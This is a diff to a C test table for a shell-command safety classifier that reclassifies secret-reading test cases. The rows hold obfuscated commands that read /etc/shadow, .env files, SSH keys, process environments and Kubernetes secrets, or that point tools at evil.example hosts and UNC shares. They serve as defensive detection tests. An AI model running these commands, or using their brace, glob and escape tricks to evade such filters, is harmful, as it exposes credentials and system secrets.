@@ -9,9 +9,9 @@
  *  - the secret-path and UNC rules judge every brace alternative and the
  *    word with its escapes and variables ($Q, ${...}, $env:Q, %Q%, ^) taken
  *    out;
- *  - a glob names a secret when a sensitive name matches it with enough
+ *  - a glob names a secret when a secret name matches it with enough
  *    fixed positions ('?' and '[...]' count, '*' does not): one under a
- *    parent that makes the name sensitive (etc, .aws, .kube, proc/<pid>),
+ *    parent that makes the name secret (etc, .aws, .kube, proc/<pid>),
  *    two for a dot-file glob, three elsewhere; "*.ext" is judged by its
  *    extension alone; the matcher is linear;
  *  - assignments: quoted and attached printf -v, subscripts, NAME[i]=;
@@ -74,8 +74,8 @@ static const R5Row r5_rows[] = {
     { "kubectl get pods --serve{r..r}=evil.example", CMD_READ, 0, R5_B },
     { "kubectl get pods --serve{r..r} evil.example", CMD_READ, 0, R5_B },
     { "helm list --kube-apiserve{r..r} evil:6443", CMD_READ, 0, R5_B },
-    { "kubectl get secret{s..s} -o yaml", CMD_READ, 1, R5_B },
-    { "kubectl get {s..s}ecrets -o yaml", CMD_READ, 1, R5_B },
+    { "kubectl get secret{s..s} -o yaml", CMD_SENSITIVE, 1, R5_B },
+    { "kubectl get {s..s}ecrets -o yaml", CMD_SENSITIVE, 1, R5_B },
     { "kubectl get pods {1..1}{--server=evil.example,-A}", CMD_READ, 0, R5_B },
     { "docker ps --hos{t..t} evil.example:2375", CMD_READ, 0, R5_B },
     { "systemctl status x -{H..H} evil.example", CMD_READ, 0, R5_B },
@@ -94,8 +94,8 @@ static const R5Row r5_rows[] = {
     { "gc $Q\\\\evil\\share\\f", R5_ANY_LEVEL, 1, R5_U },
     /* Critical 5: the secret half on the Unknown ruleset; the host-flag
      * half and the splat are network reads */
-    { "kubectl get sec%OS:~0,0%rets -o yaml", CMD_READ, 1, R5_U },
-    { "kubectl get sec^rets -o yaml", CMD_READ, 1, R5_U },
+    { "kubectl get sec%OS:~0,0%rets -o yaml", CMD_SENSITIVE, 1, R5_U },
+    { "kubectl get sec^rets -o yaml", CMD_SENSITIVE, 1, R5_U },
     { "kubectl get pods --ser%OS:~0,0%ver=evil.example", CMD_READ, 0, R5_U },
     { "docker ps --ho%OS:~0,0%st evil.example:2375", CMD_READ, 0, R5_U },
     { "kubectl get pods %X%", CMD_READ, 0, R5_B },
@@ -106,46 +106,46 @@ static const R5Row r5_rows[] = {
     { "psql -h evil.example -c \"select 1\"", CMD_READ, 0, R5_B },
     { "ping -c1 abc.evil.example", CMD_READ, 0, R5_B },
     /* Important 6: secret paths through braces and escapes */
-    { "cat /etc/{shadow,passwd}", CMD_READ, 1, R5_B },
-    { "cat /etc/shado{w,}", CMD_READ, 1, R5_B },
-    { "cat .en{v,}", CMD_READ, 1, R5_B },
-    { "cat /etc/shado{w..w}", CMD_READ, 1, R5_B },
-    { "cat .en{v..v}", CMD_READ, 1, R5_B },
-    { "cat /etc/{s..s}hadow", CMD_READ, 1, R5_B },
-    { "type .e^nv", CMD_READ, 1, R5_U },
-    { "type .e%OS:~0,0%nv", CMD_READ, 1, R5_U },
-    { "cat /etc/sha^dow", CMD_READ, 1, R5_U },
+    { "cat /etc/{shadow,passwd}", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/shado{w,}", CMD_SENSITIVE, 1, R5_B },
+    { "cat .en{v,}", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/shado{w..w}", CMD_SENSITIVE, 1, R5_B },
+    { "cat .en{v..v}", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/{s..s}hadow", CMD_SENSITIVE, 1, R5_B },
+    { "type .e^nv", CMD_SENSITIVE, 1, R5_U },
+    { "type .e%OS:~0,0%nv", CMD_SENSITIVE, 1, R5_U },
+    { "cat /etc/sha^dow", CMD_SENSITIVE, 1, R5_U },
     { "cat /etc/sha${X}dow", R5_ANY_LEVEL, 1, R5_B },
     /* Important 7: globs */
-    { "cat /etc/sh?dow", CMD_READ, 1, R5_B },
-    { "cat /etc/s*", CMD_READ, 1, R5_B },
-    { "cat /etc/?hadow", CMD_READ, 1, R5_B },
-    { "cat /etc/[s]hadow", CMD_READ, 1, R5_B },
-    { "cat /etc/*shadow", CMD_READ, 1, R5_B },
-    { "cat /etc/g*", CMD_READ, 1, R5_B },
-    { "cat .e*", CMD_READ, 1, R5_B },
-    { "cat ./.e*", CMD_READ, 1, R5_B },
-    { "cat ?env", CMD_READ, 1, R5_B },
-    { "cat .??v", CMD_READ, 1, R5_B },
-    { "cat *_rsa", CMD_READ, 1, R5_B },
-    { "cat ?d_rsa", CMD_READ, 1, R5_B },
-    { "cat server.k*", CMD_READ, 1, R5_B },
-    { "cat *.p?m", CMD_READ, 1, R5_B },
-    { "cat *.tfstat?", CMD_READ, 1, R5_B },
-    { "cat terraform.tf*", CMD_READ, 1, R5_B },
-    { "cat /proc/self/en*", CMD_READ, 1, R5_B },
-    { "cat /proc/1/?nviron", CMD_READ, 1, R5_B },
-    { "cat /etc/shadow-", CMD_READ, 1, R5_B },
-    { "cat /etc/shadow?", CMD_READ, 1, R5_B },
-    { "cat /e*/shadow", CMD_READ, 1, R5_B },
-    { "cat /*/shadow", CMD_READ, 1, R5_B },
-    { "cat /etc/./shadow", CMD_READ, 1, R5_B },
-    { "cat /etc/x/../shadow", CMD_READ, 1, R5_B },
-    /* At the Unknown stop */
+    { "cat /etc/sh?dow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/s*", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/?hadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/[s]hadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/*shadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/g*", CMD_SENSITIVE, 1, R5_B },
+    { "cat .e*", CMD_SENSITIVE, 1, R5_B },
+    { "cat ./.e*", CMD_SENSITIVE, 1, R5_B },
+    { "cat ?env", CMD_SENSITIVE, 1, R5_B },
+    { "cat .??v", CMD_SENSITIVE, 1, R5_B },
+    { "cat *_rsa", CMD_SENSITIVE, 1, R5_B },
+    { "cat ?d_rsa", CMD_SENSITIVE, 1, R5_B },
+    { "cat server.k*", CMD_SENSITIVE, 1, R5_B },
+    { "cat *.p?m", CMD_SENSITIVE, 1, R5_B },
+    { "cat *.tfstat?", CMD_SENSITIVE, 1, R5_B },
+    { "cat terraform.tf*", CMD_SENSITIVE, 1, R5_B },
+    { "cat /proc/self/en*", CMD_SENSITIVE, 1, R5_B },
+    { "cat /proc/1/?nviron", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/shadow-", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/shadow?", CMD_SENSITIVE, 1, R5_B },
+    { "cat /e*/shadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /*/shadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/./shadow", CMD_SENSITIVE, 1, R5_B },
+    { "cat /etc/x/../shadow", CMD_SENSITIVE, 1, R5_B },
+    /* At the Sensitive stop */
     { "dir\\\\evil\\share", R5_ANY_LEVEL, 1, R5_U },
     { "type\\\\evil\\share\\f", R5_ANY_LEVEL, 1, R5_U },
     { "cd\\\\evil", R5_ANY_LEVEL, 1, R5_U },
-    { "psql \"host=localhost passfile=//evil/share/p\" -c \"select 1\"", CMD_UNKNOWN, 0, R5_B },
+    { "psql \"host=localhost passfile=//evil/share/p\" -c \"select 1\"", CMD_SENSITIVE, 0, R5_B },
     /* Must stay clean */
     { "docker ps --format '{{.Names}}'", CMD_READ, 0, R5_B },
     { "kubectl get pods -o jsonpath='{.items[*].metadata.name}'", CMD_READ, 0, R5_B },
@@ -203,7 +203,7 @@ static int r5_check(const char *cmd, CmdPlatform plat, CmdSafetyLevel level, int
     CmdSafetyLevel worst = CMD_READ;
     for (int i = 0; i < 4; i++)
         if (m & CMD_MASK_OF(i)) worst = (CmdSafetyLevel)i;
-    int got = (m & CMD_MASK_SENSITIVE) != 0;
+    int got = (m & CMD_MASK_SECRETS) != 0;
     int ok = (level == R5_ANY_LEVEL || worst == level) && got == marker;
     if (!ok)
         printf("  r5 mismatch: [%.200s] platform %d: class %d marker %d reason \"%s\"; want %d %d\n",
